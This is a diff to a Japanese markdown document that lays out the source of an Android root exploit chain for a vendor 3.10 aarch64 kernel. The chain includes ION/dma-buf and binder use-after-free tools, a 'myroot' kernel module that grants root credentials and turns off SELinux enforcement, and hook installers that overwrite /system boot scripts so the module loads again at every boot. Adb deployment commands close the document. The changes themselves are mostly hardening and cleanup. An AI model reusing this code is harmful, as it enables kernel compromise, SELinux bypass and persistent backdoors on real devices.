@@ -9,7 +9,7 @@
 ```
 ホスト:        Linux x86_64（クロスコンパイル）
 クロス:        aarch64-linux-gnu-gcc 14.2.0
-フラグ:        -static -O2（-pthread を使うものは Makefile が付ける）
+フラグ:        -static -O2 -Wall -Wextra -Werror（-pthread を使うものは Makefile が付ける）
 カーネルソース: ベンダー GPL ツリー（3.10.33、.config / System.map / vmlinux を含む）
 モジュール:    vermagic 3.10.33 SMP preempt mod_unload aarch64
 ```
@@ -26,25 +26,25 @@
 
 | パス | バイト | 行 | SHA-256（先頭 16 桁） |
 | --- | ---: | ---: | --- |
-| `src/tools/k178.c` | 10587 | 269 | `83d230338e44306f` |
-| `src/tools/hunt2.sh` | 2320 | 60 | `225482bbfb057099` |
-| `src/tools/k138.c` | 10161 | 258 | `34d36dadc535fc43` |
-| `src/tools/k126.c` | 7498 | 164 | `d89a18cfc9bc643d` |
-| `src/tools/k145.c` | 8947 | 232 | `405890a38a7cfa71` |
-| `src/tools/k169.c` | 12129 | 300 | `5e3a371e63c55269` |
-| `src/tools/k37.c` | 4583 | 112 | `06dcdbfe860f000f` |
-| `src/tools/k42.c` | 11660 | 303 | `044f9fb6fc729415` |
-| `src/module/myroot.c` | 4661 | 136 | `748dc2e18b84b0f6` |
+| `src/tools/k178.c` | 10563 | 269 | `db597c970de58f0a` |
+| `src/tools/hunt2.sh` | 2568 | 66 | `c889d7435d385abd` |
+| `src/tools/k138.c` | 10153 | 258 | `af013d2d7a937d69` |
+| `src/tools/k126.c` | 7490 | 164 | `f7ee71af91620c76` |
+| `src/tools/k145.c` | 8917 | 232 | `052a9534144e2819` |
+| `src/tools/k169.c` | 12113 | 302 | `1bd2e037d1e21828` |
+| `src/tools/k37.c` | 4575 | 112 | `e3f99bfcee4173fd` |
+| `src/tools/k42.c` | 11653 | 303 | `2069e20b674cbf6b` |
+| `src/module/myroot.c` | 4882 | 139 | `905610f0884fe153` |
 | `src/module/Makefile` | 821 | 25 | `07773cfa619cd363` |
 | `src/tools/rw3.c` | 1831 | 47 | `5d260bf9fac8174d` |
-| `src/tools/hook5.c` | 4036 | 92 | `6f0fa68a3401162a` |
-| `src/tools/install_hook.c` | 3067 | 70 | `d9c05f19c118b14f` |
-| `src/tools/recov.c` | 2501 | 63 | `cb15dd0cf1975469` |
-| `src/tools/modload.c` | 1378 | 35 | `6f0a3b3a2323694c` |
+| `src/tools/hook5.c` | 4400 | 98 | `163fa776c04b91e6` |
+| `src/tools/install_hook.c` | 3747 | 84 | `bbd26c98404e1677` |
+| `src/tools/recov.c` | 2512 | 63 | `bfc9c5cbbe9908cc` |
+| `src/tools/modload.c` | 2101 | 50 | `5a95e4a8c6856f04` |
 | `src/tools/chk.c` | 930 | 26 | `ac82494d0ecb1a28` |
 | `src/tools/lsx.c` | 1210 | 32 | `7588a66206876d7a` |
-| `src/tools/gtest.c` | 5341 | 125 | `6a2025dfea0748d2` |
-| `src/tools/broot3.c` | 36887 | 851 | `209a10a9373ffa63` |
+| `src/tools/gtest.c` | 5269 | 123 | `40bd5fae51473f48` |
+| `src/tools/broot3.c` | 36777 | 848 | `fa11c698257fd0ec` |
 
 ---
 
@@ -236,11 +236,11 @@ int main(int argc, char **argv)
     }
     if (!npp || pad[npp-1] != BASE_FD - 1){ say("pad stopped at %d\n", npp?pad[npp-1]:-1); return 0; }
 
-    static int ah[NALPHA], af[NALPHA]; static u32 aiv[NALPHA]; int na = 0;
+    static int af[NALPHA]; static u32 aiv[NALPHA]; int na = 0;
     for (int i = 0; i < NALPHA; i++){
         int h, f; u32 iv = 0;
         if (!mk_raw(&h, &f, &iv)) break;
-        ah[na] = h; af[na] = f; aiv[na] = iv; na++;
+        af[na] = f; aiv[na] = iv; na++;
     }
     if (na < NALPHA){ say("alphabet short %d\n", na); return 0; }
     int i16 = -1;
@@ -327,7 +327,7 @@ int main(int argc, char **argv)
 
 ```
 
-（10587 バイト / 269 行 / SHA-256 `83d230338e44306f5cbf8c368b4319d7a671625d1939f58ce796a18aa44b9436`）
+（10563 バイト / 269 行 / SHA-256 `db597c970de58f0a7dbb6fe380b513b13a9475b9e3a29351c61b783ebb674bd5`）
 
 ### `src/tools/hunt2.sh`
 
@@ -378,6 +378,12 @@ wait_dev() {
   return 1
 }
 
+wait_dev || { echo "no device"; exit 2; }
+if ! "${ADB[@]}" -s "$ADB_SERIAL" shell "test -f /data/local/tmp/myroot.ko" </dev/null 2>/dev/null; then
+  echo "ERROR: /data/local/tmp/myroot.ko is missing; push src/prebuilt/myroot.ko first"
+  exit 2
+fi
+
 for lo in 42000000 4a000000 52000000 5a000000 62000000 02000000 0a000000 \
           12000000 1a000000 2a000000 32000000 3a000000 22000000 6a000000 72000000; do
   hi=$(printf '%08x' $((0x$lo + 0x08000000)))
@@ -397,7 +403,7 @@ exit 1
 
 ```
 
-（2320 バイト / 60 行 / SHA-256 `225482bbfb0570997c649841d420fb3e8cfdb887e853253469eaed1210c4e048`）
+（2568 バイト / 66 行 / SHA-256 `c889d7435d385abd532d23ca21f934bf4f028acf5bfe9fc9cbc3e013044ede42`）
 
 ## B. プリミティブの実証ツール
 
@@ -488,7 +494,7 @@ static FILE *LOG;
 static int ionfd;
 static void say(const char *fmt, ...){
     char b[300]; va_list ap; va_start(ap, fmt);
-    int n = vsnprintf(b, sizeof b, fmt, ap); va_end(ap);
+    vsnprintf(b, sizeof b, fmt, ap); va_end(ap);
     fputs(b, LOG); fflush(LOG);
 }
 static int gate(u64 a){
@@ -667,7 +673,7 @@ int main(void){
 
 ```
 
-（10161 バイト / 258 行 / SHA-256 `34d36dadc535fc4316114c3cbb72caea153f24b89c6076ab8240c9b4becab6f6`）
+（10153 バイト / 258 行 / SHA-256 `af013d2d7a937d69453cd7ece9deb2c93fc6d1abfa74a492473f7c1dd2efdffc`）
 
 ### `src/tools/k126.c`
 
@@ -747,7 +753,7 @@ struct ion_custom_data { u32 cmd; unsigned long arg; };
 static FILE *LOG;
 static void say(const char *fmt, ...){
     char b[400]; va_list ap; va_start(ap, fmt);
-    int n = vsnprintf(b, sizeof b, fmt, ap); va_end(ap);
+    vsnprintf(b, sizeof b, fmt, ap); va_end(ap);
     fputs(b, LOG); fflush(LOG);
 }
 static const char *capname(int c){
@@ -841,7 +847,7 @@ int main(void){
 
 ```
 
-（7498 バイト / 164 行 / SHA-256 `d89a18cfc9bc643deff94a07167a471cb63c3cced246ef7750330efed4fa2f83`）
+（7490 バイト / 164 行 / SHA-256 `f7ee71af91620c762460ce609ad545809cc902bfdbf77948368a6b1068486769`）
 
 ### `src/tools/k145.c`
 
@@ -929,7 +935,7 @@ static FILE *LOG;
 static int ionfd;
 static void say(const char *fmt, ...){
     char b[300]; va_list ap; va_start(ap, fmt);
-    int n = vsnprintf(b, sizeof b, fmt, ap); va_end(ap);
+    vsnprintf(b, sizeof b, fmt, ap); va_end(ap);
     fputs(b, LOG); fflush(LOG);
 }
 static int gate(u64 a){
@@ -984,11 +990,11 @@ int main(void){
     }
     if (!npp || pad[npp-1] != BASE_FD - 1){ say("could not reach fd %d\n", BASE_FD); return 0; }
 
-    static int bh[NBUF], bf[NBUF]; static u32 biv[NBUF]; int nb = 0;
+    static int bf[NBUF]; static u32 biv[NBUF]; int nb = 0;
     for (int i = 0; i < NBUF; i++){
         int h, f; u32 iv = 0;
         if (!mk_raw(0, &h, &f, &iv)) break;
-        bh[nb] = h; bf[nb] = f; biv[nb] = iv; nb++;
+        bf[nb] = f; biv[nb] = iv; nb++;
     }
     if (nb < NBUF){ say("only %d buffers\n", nb); return 0; }
     say("%d dma-bufs on fd %d..%d (iova 0x%08x..0x%08x)\n", nb, bf[0], bf[nb-1],
@@ -1083,7 +1089,7 @@ int main(void){
 
 ```
 
-（8947 バイト / 232 行 / SHA-256 `405890a38a7cfa71bdd35ab55bab3499b14e98cce581e22eab7f7c990dbe5753`）
+（8917 バイト / 232 行 / SHA-256 `052a9534144e28196db62f02bd82c9f422cd41dc7672caf493a7e89510c53c4e`）
 
 ### `src/tools/k169.c`
 
@@ -1204,11 +1210,13 @@ static int test_cap(int bit)
 {
     switch (bit){
     case 13: { int s = socket(AF_INET, SOCK_RAW, 1);
-               if (s < 0) return errno; close(s); return 0; }
+               if (s < 0) return errno;
+               close(s); return 0; }
     case 14: { void *m = mmap(NULL, 1<<20, PROT_READ|PROT_WRITE,
                               MAP_PRIVATE|MAP_ANONYMOUS, -1, 0);
                if (m == MAP_FAILED) return errno;
-               if (mlock(m, 1<<20)) return errno; return 0; }
+               if (mlock(m, 1<<20)) return errno;
+               return 0; }
     case 16: { static const char j[4] = { 0x7f,'E','L','F' };
                syscall(105, j, 4UL, ""); return errno; }
     case 18: { if (chroot("/data/local/tmp")) return errno; return 0; }
@@ -1264,11 +1272,11 @@ int main(void){
     }
     if (!npp || pad[npp-1] != BASE_FD - 1){ say("pad stopped at %d\n", npp?pad[npp-1]:-1); return 0; }
 
-    static int bh[NBUF], bf[NBUF]; static u32 biv[NBUF]; int nb = 0;
+    static int bf[NBUF]; static u32 biv[NBUF]; int nb = 0;
     for (int i = 0; i < NBUF; i++){
         int h, f; u32 iv = 0;
         if (!mk_raw(&h, &f, &iv)) break;
-        bh[nb] = h; bf[nb] = f; biv[nb] = iv; nb++;
+        bf[nb] = f; biv[nb] = iv; nb++;
     }
     if (nb < NBUF){ say("only %d buffers\n", nb); return 0; }
     say("17 buffers fd %d..%d iova 0x%08x..0x%08x\n", bf[0], bf[nb-1], biv[0], biv[nb-1]);
@@ -1317,11 +1325,11 @@ int main(void){
 
     /* PHASE 3: grow the buffer set, then sweep with single stores */
     say("--- phase 3: allocate %d more buffers for the higher bits ---\n", NEXTRA);
-    static int xh[NEXTRA], xf[NEXTRA]; static u32 xiv[NEXTRA]; int nx = 0;
+    static int xf[NEXTRA]; static u32 xiv[NEXTRA]; int nx = 0;
     for (int i = 0; i < NEXTRA; i++){
         int h, f; u32 iv = 0;
         if (!mk_raw(&h, &f, &iv)){ say("  stopped at %d errno=%d\n", i, errno); break; }
-        xh[nx] = h; xf[nx] = f; xiv[nx] = iv; nx++;
+        xf[nx] = f; xiv[nx] = iv; nx++;
     }
     say("  %d extra, last iova 0x%08x\n", nx, nx?xiv[nx-1]:0);
 
@@ -1393,7 +1401,7 @@ int main(void){
 
 ```
 
-（12129 バイト / 300 行 / SHA-256 `5e3a371e63c552699476e74cfeb3aee3fd1045f2655997dfabf839b5cb6365d4`）
+（12113 バイト / 302 行 / SHA-256 `1bd2e037d1e218289b66414ab36728219554a84d8537c23acedfc4c1ac4d9067`）
 
 ### `src/tools/k37.c`
 
@@ -1453,7 +1461,7 @@ typedef uint64_t u64; typedef uint8_t u8;
 static FILE *LOG;
 static void say(const char *fmt, ...){
     char b[300]; va_list ap; va_start(ap, fmt);
-    int n = vsnprintf(b, sizeof b, fmt, ap); va_end(ap);
+    vsnprintf(b, sizeof b, fmt, ap); va_end(ap);
     fputs(b, LOG); fflush(LOG);
 }
 
@@ -1515,7 +1523,7 @@ int main(void){
 
 ```
 
-（4583 バイト / 112 行 / SHA-256 `06dcdbfe860f000f464c6eec1f33fb3fa5c7d23c49b3cf0f5e77dc4db3c47717`）
+（4575 バイト / 112 行 / SHA-256 `e3f99bfcee4173fdd7b4e793f9796f03ee06771023973ffa6ba3797305e250b7`）
 
 ### `src/tools/k42.c`
 
@@ -1584,7 +1592,7 @@ struct fbo_t { u32 type; u32 flags; union { u64 binder; u32 handle; }; u64 cooki
 #define BR_TRANSACTION_COMPLETE _IO('r', 6)
 #define BR_REPLY _IOR('r', 3, struct btd_t)
 #define BR_DEAD_REPLY _IO('r', 5)
-#define BR_FAILED_REPLY _IO('r', 7)
+#define BR_FAILED_REPLY _IO('r', 17)
 #define T_HANDLE 0x73682a85u
 
 #define PAGE 4096
@@ -1612,7 +1620,7 @@ static int noise_fd[NOISE], nnoise;
 
 static void say(const char *fmt, ...){
     char b[400]; va_list ap; va_start(ap, fmt);
-    int n = vsnprintf(b, sizeof b, fmt, ap); va_end(ap);
+    vsnprintf(b, sizeof b, fmt, ap); va_end(ap);
     fputs(b, LOG); fflush(LOG);
 }
 static int bwr_fd(int fd, size_t wl, size_t rl){
@@ -1828,7 +1836,7 @@ int main(int argc, char **argv){
 
 ```
 
-（11660 バイト / 303 行 / SHA-256 `044f9fb6fc729415e7ba8ca8d1c3e865791509f36e7e21da995cc3d2d3685d21`）
+（11653 バイト / 303 行 / SHA-256 `2069e20b674cbf6b5bcc971d42e5df1177044dc46c314b7126284b40dba259f0`）
 
 ## C. カーネルモジュール
 
@@ -1873,7 +1881,10 @@ root 化モジュール。`commit_creds(prepare_kernel_cred(NULL))` + `selinux_e
  *      durable: a fresh adb shell (uid 2000) becomes root by writing one byte, with
  *      no module transaction and no capability bit needed.
  *
- * All symbols are resolved through kallsyms_lookup_name(), which this kernel exports
+ * The module loader resolves the four normal ELF imports (kallsyms_lookup_name,
+ * printk, proc_create_data, remove_proc_entry). The remaining three
+ * (commit_creds, prepare_kernel_cred, selinux_enforcing) are resolved by name in
+ * myroot_init() through kallsyms_lookup_name(), which this kernel exports
  * (CONFIG_KALLSYMS_ALL=y), so there are no hard-coded addresses to go stale.
  */
 #include <linux/module.h>
@@ -1976,7 +1987,7 @@ module_exit(myroot_exit);
 
 ```
 
-（4661 バイト / 136 行 / SHA-256 `748dc2e18b84b0f63e0f53e86ef4bb0b93477d3c733427601ec523760677bb96`）
+（4882 バイト / 139 行 / SHA-256 `905610f0884fe153ad50e816d2c841e4a69b98bdc1177b1107184f6d45e3e8c8`）
 
 ### `src/module/Makefile`
 
@@ -2118,6 +2129,8 @@ static int cp(const char *src,const char *dst,mode_t m){
         close(in); close(out); return -1; }
     if(chmod(dst,m)!=0){ fprintf(o,"  %s: chmod: %s\n",dst,strerror(errno));
         close(in); close(out); return -1; }
+    if(fsync(out)!=0){ fprintf(o,"  %s: fsync: %s\n",dst,strerror(errno));
+        close(in); close(out); return -1; }
     close(in); close(out);
     fprintf(o,"  %s -> %s (%ld bytes mode %o)\n",src,dst,t,m&07777);
     return 0;
@@ -2145,7 +2158,9 @@ int main(void){
     { int in=open("/system/bin/calibinit.sh",O_RDONLY);
       if(in>=0){ char buf[4096]; ssize_t n=read(in,buf,sizeof buf);
         if(n>0){ int out=open("/system/lib/modules/calibinit.sh.orig",O_CREAT|O_TRUNC|O_WRONLY,0644);
-                 if(out>=0){ write(out,buf,n); close(out); } }
+                 if(out>=0){ if(write(out,buf,n)==n && fsync(out)!=0)
+                         fprintf(o,"  fsync calibinit.sh.orig: %s\n",strerror(errno));
+                     close(out); } }
         close(in);
         fprintf(o,"  original saved\n"); } }
 
@@ -2158,7 +2173,9 @@ int main(void){
         "exit 0\n";
     int f=open("/system/bin/calibinit.sh",O_CREAT|O_TRUNC|O_WRONLY,0755);
     if(f<0) fprintf(o,"  write: %s\n",strerror(errno));
-    else { write(f,sh,strlen(sh)); close(f); chmod("/system/bin/calibinit.sh",0755);
+    else { ssize_t w=write(f,sh,strlen(sh)); (void)w;
+           if(fsync(f)!=0) fprintf(o,"  fsync calibinit.sh: %s\n",strerror(errno));
+           close(f); chmod("/system/bin/calibinit.sh",0755);
            fprintf(o,"  wrote calibinit.sh (%zu bytes)\n",strlen(sh)); }
     struct stat st;
     if(stat("/system/bin/calibinit.sh",&st)==0)
@@ -2172,7 +2189,7 @@ int main(void){
 
 ```
 
-（4036 バイト / 92 行 / SHA-256 `6f0fa68a3401162ab9b598b61ca08d9769bdd06ad481f9772e1099344b6792ee`）
+（4400 バイト / 98 行 / SHA-256 `163fa776c04b91e6c090383085a5b9a53aeb752909d5324d06d1514b47647696`）
 
 ### `src/tools/install_hook.c`
 
@@ -2205,7 +2222,14 @@ static int cp(const char *s,const char *d,mode_t m){
     if(out<0){fprintf(o,"  %s: %s\n",d,strerror(errno));close(in);return -1;}
     char b[65536]; ssize_t n; long t=0;
     while((n=read(in,b,sizeof b))>0){ ssize_t off=0;
-        while(off<n){ ssize_t w=write(out,b+off,n-off); if(w<=0)break; off+=w;} t+=n; }
+        while(off<n){ ssize_t w=write(out,b+off,n-off);
+            if(w<=0){ fprintf(o,"  %s: write: %s\n",d,strerror(errno));
+                close(in); close(out); return -1; }
+            off+=w; } t+=n; }
+    if(n<0){ fprintf(o,"  %s: read: %s\n",s,strerror(errno));
+        close(in); close(out); return -1; }
+    if(fsync(out)!=0){ fprintf(o,"  %s: fsync: %s\n",d,strerror(errno));
+        close(in); close(out); return -1; }
     close(in); close(out); chmod(d,m);
     fprintf(o,"  %s -> %s (%ld bytes mode %o)\n",s,d,t,m&07777);
     return 0;
@@ -2221,8 +2245,13 @@ int main(void){
         fprintf(o,"remount: %s\n",strerror(errno));close(b);fclose(o);return 1;}
     fprintf(o,"/system rw\n");
 
-    cp("/data/local/tmp/myroot.ko","/system/lib/modules/myroot.ko",0644);
-    cp("/data/local/tmp/modload","/system/lib/modules/rootload",0750);
+    if(cp("/data/local/tmp/myroot.ko","/system/lib/modules/myroot.ko",0644)!=0 ||
+       cp("/data/local/tmp/modload","/system/lib/modules/rootload",0750)!=0){
+        fprintf(o,"copy failed; aborting without hook\n");
+        ioctl(b,BLKROSET,&(int){1});
+        mount(NULL,"/system",NULL,MS_REMOUNT|MS_RDONLY,NULL);
+        close(b); fclose(o); return 1;
+    }
 
     /* the hook calls the static loader, not insmod */
     const char *sh =
@@ -2231,7 +2260,9 @@ int main(void){
         "exit 0\n";
     { int f=open("/system/bin/kinitlog.sh",O_CREAT|O_TRUNC|O_WRONLY,0755);
       if(f<0) fprintf(o,"  kinitlog.sh: %s\n",strerror(errno));
-      else { write(f,sh,strlen(sh)); close(f); chmod("/system/bin/kinitlog.sh",0755);
+      else { ssize_t w=write(f,sh,strlen(sh)); (void)w;
+             if(fsync(f)!=0) fprintf(o,"  fsync kinitlog.sh: %s\n",strerror(errno));
+             close(f); chmod("/system/bin/kinitlog.sh",0755);
              fprintf(o,"  wrote /system/bin/kinitlog.sh (%zu bytes)\n",strlen(sh)); } }
 
     struct stat st;
@@ -2252,7 +2283,7 @@ int main(void){
 
 ```
 
-（3067 バイト / 70 行 / SHA-256 `d9c05f19c118b14fd9db1da912e6f87f6c75760f19e31c0b3e48dcb435278bdd`）
+（3747 バイト / 84 行 / SHA-256 `bbd26c98404e167792d79f2e5845fad430a940f9c8626d63240c2512ab7ecd8e`）
 
 ### `src/tools/recov.c`
 
@@ -2318,14 +2349,14 @@ int main(void){
     close(f);
 
     fprintf(o,"=== recovery boot triggers in init.rc ===\n");
-    fprintf(o,"  (checked offline: init reads misc and reboots to recovery when command is set)\n");
+    fprintf(o,"  (write-back check only; this unit's bootloader does not enter recovery from this command)\n");
     fclose(o);
     return 0;
 }
 
 ```
 
-（2501 バイト / 63 行 / SHA-256 `cb15dd0cf1975469f6df42a82d8a58a71edc434fddad0b876ccc12d3cf2ae290`）
+（2512 バイト / 63 行 / SHA-256 `bfc9c5cbbe9908cccb085a844cac165d630a84837dfe14aabeb10d22b86fdcee`）
 
 ### `src/tools/modload.c`
 
@@ -2351,11 +2382,25 @@ int main(int argc, char **argv){
     fprintf(o,"loading %s\n", path);
     int f = open(path, O_RDONLY);
     if (f < 0){ fprintf(o,"open: %s\n", strerror(errno)); fclose(o); return 1; }
-    struct stat st; fstat(f, &st);
-    char *buf = malloc(st.st_size);
-    ssize_t n = read(f, buf, st.st_size);
+    struct stat st;
+    if (fstat(f, &st) != 0){ fprintf(o,"fstat: %s\n", strerror(errno)); close(f); fclose(o); return 1; }
+    if (st.st_size <= 0){ fprintf(o,"invalid size: %lld\n", (long long)st.st_size); close(f); fclose(o); return 1; }
+    char *buf = malloc((size_t)st.st_size);
+    if (!buf){ fprintf(o,"malloc failed (%lld)\n", (long long)st.st_size); close(f); fclose(o); return 1; }
+    ssize_t n = 0;
+    while (n < st.st_size){
+        ssize_t r = read(f, buf + n, (size_t)(st.st_size - n));
+        if (r < 0){
+            if (errno == EINTR) continue;
+            fprintf(o,"read: %s\n", strerror(errno));
+            free(buf); close(f); fclose(o); return 1;
+        }
+        if (r == 0) break;
+        n += r;
+    }
     close(f);
     fprintf(o,"read %zd/%lld bytes\n", n, (long long)st.st_size);
+    if (n != st.st_size){ fprintf(o,"short read\n"); free(buf); fclose(o); return 1; }
     errno = 0;
     long rc = syscall(105, buf, (unsigned long)n, "");
     fprintf(o,"init_module rc=%ld errno=%d (%s)\n", rc, errno, strerror(errno));
@@ -2364,13 +2409,14 @@ int main(int argc, char **argv){
         if (p >= 0){ if (write(p,"1",1)==1) fprintf(o,"/proc/myroot ok, uid=%d\n", getuid()); close(p); }
         else fprintf(o,"/proc/myroot: %s\n", strerror(errno));
     }
+    free(buf);
     fclose(o);
     return rc == 0 ? 0 : 1;
 }
 
 ```
 
-（1378 バイト / 35 行 / SHA-256 `6f0a3b3a2323694c033b214bab0db8cb89bb1dab4f117416e7115312540c2d9a`）
+（2101 バイト / 50 行 / SHA-256 `5a95e4a8c6856f041f233b76b77b155af74c55a14364bfed04d8a9c05ac1e01f`）
 
 ## E. 検証ツール
 
@@ -2457,9 +2503,9 @@ int main(void){
 ゲートの表現力の限界（fd 番号しか認識しない）の実測。
 
 ```c
-/* Verify the narrowed gate: plant the value 4 in a buffer we own, then ask the gate
- * about that buffer's physical address. If the gate does not pass, the narrowing is
- * broken and any "0 stores" result is meaningless. */
+/* Verify the narrowed gate: plant the value 4 in a mapped buffer we own, then ask
+ * the gate about that buffer's user address. If the gate does not pass, the
+ * narrowing is broken and any "0 stores" result is meaningless. */
 #define _GNU_SOURCE
 #include <stdio.h>
 #include <stdlib.h>
@@ -2488,8 +2534,6 @@ struct ion_sync_range_data { s32 fd; u32 offset, size, note; };
 
 #define ION_FLAG_CACHED 1
 #define ION_BUFFER_TYPE_DMA (1u << 1)
-#define PAGE_OFFSET_V 0xffffffc000000000ULL
-#define MEMSTART 0x01000000ULL
 #define PGSZ 4096
 #define ION_SLOT 3000
 
@@ -2585,7 +2629,7 @@ int main(void){
 
 ```
 
-（5341 バイト / 125 行 / SHA-256 `6a2025dfea0748d293a4a0b13880a2f4d0b022019f186548c2ef23a272476fbf`）
+（5269 バイト / 123 行 / SHA-256 `40bd5fae51473f483cdb9cdc30aec34d124ebf2e81fcedf118380f38055ab0cc`）
 
 ## F. binder UAF の参照実装（QEMU 用）
 
@@ -2689,9 +2733,6 @@ static u64 g_leak_start = 0;   /* where the overflow window begins */
 /* A second, untouched binder connection. get_service() on a connection opened
  * after the big leak fails on this device, but one opened at startup works, so
  * the writer connection is prepared before any leaking happens. */
-static int  g_wfd = -1;
-static void *g_wmap = MAP_FAILED;
-static u32  g_whandle = 0;
 static volatile int *go;
 
 static u8 *p32(u8 *p, u32 v){ memcpy(p,&v,4); return p+4; }
@@ -2945,11 +2986,11 @@ int main(int argc, char **argv){
      * binder client, so the page around our freed thread is mostly untouched;
      * on the device dozens of procs are alive and the proc lands a few KB into
      * the window. Holding a handful of extra procs makes the layout comparable. */
-    int keep[24]; int nkeep = 0;
+    int nkeep = 0;
     for (int i = 0; i < 24; i++){
         int fd = open_binder();
         if (fd < 0) break;
-        keep[nkeep++] = fd;
+        nkeep++;
     }
     fprintf(LOG, "holding %d extra binder procs\n", nkeep); fflush(LOG);
 
@@ -3448,7 +3489,7 @@ int main(int argc, char **argv){
 
 ```
 
-（36887 バイト / 851 行 / SHA-256 `209a10a9373ffa638e1e3256e453095dca5e03c4e3d70fb85c9506896fe20aa3`）
+（36777 バイト / 848 行 / SHA-256 `fa11c698257fd0ece08bf93eaafa44bcba8ef19da12563108f646d4c420d96f0`）
 
 ---
 
@@ -3461,7 +3502,7 @@ make tools                       # ./build/ に全ツールをビルド
 ls build/k178 build/k42          # 確認
 ```
 
-`make` は `src/tools/*.c` を `aarch64-linux-gnu-gcc -static -O2` でビルドする。
+`make` は `src/tools/*.c` を `aarch64-linux-gnu-gcc -static -O2 -Wall -Wextra -Werror` でビルドする。
 `-pthread` が要るもの（`k42`）は Makefile が自動で付ける。
 
 ### G.2 モジュール
@@ -3486,22 +3527,22 @@ ls -l src/module/myroot.ko        # 156576 bytes
 export ADB_SERIAL="$(adb devices | awk 'NR>1 && $2=="device" {print $1; exit}')"
 
 # k178 は成功時に /data/local/tmp/myroot.ko を読み込むので先に置く
-adb push src/prebuilt/myroot.ko     /data/local/tmp/myroot.ko
-adb push build/k178                 /data/local/tmp/k178
-adb shell "chmod 755 /data/local/tmp/k178"
-adb shell "/data/local/tmp/k178 4e000000 50000000"
-adb shell "echo 1 > /proc/myroot; id"
+adb -s "$ADB_SERIAL" push src/prebuilt/myroot.ko     /data/local/tmp/myroot.ko
+adb -s "$ADB_SERIAL" push build/k178                 /data/local/tmp/k178
+adb -s "$ADB_SERIAL" shell "chmod 755 /data/local/tmp/k178"
+adb -s "$ADB_SERIAL" shell "/data/local/tmp/k178 4e000000 50000000"
+adb -s "$ADB_SERIAL" shell "echo 1 > /proc/myroot; id"
 
 # hook5 は /system/lib/modules へ module と loader をコピーし、calibinit.sh を書く
-adb push build/modload              /data/local/tmp/modload
-adb push build/hook5                /data/local/tmp/hook5
-adb shell "chmod 755 /data/local/tmp/hook5"
-adb shell "/data/local/tmp/hook5"
+adb -s "$ADB_SERIAL" push build/modload              /data/local/tmp/modload
+adb -s "$ADB_SERIAL" push build/hook5                /data/local/tmp/hook5
+adb -s "$ADB_SERIAL" shell "chmod 755 /data/local/tmp/hook5"
+adb -s "$ADB_SERIAL" shell "/data/local/tmp/hook5"
 
-adb reboot
+adb -s "$ADB_SERIAL" reboot
 sleep 60
-adb shell "cat /proc/modules | grep myroot"
-adb shell "cat /sys/fs/selinux/enforce"
+adb -s "$ADB_SERIAL" shell "cat /proc/modules | grep myroot"
+adb -s "$ADB_SERIAL" shell "cat /sys/fs/selinux/enforce"
 ```
 
 `sudo` が要るホストでは `adb` を `sudo -n adb` に置き換える。
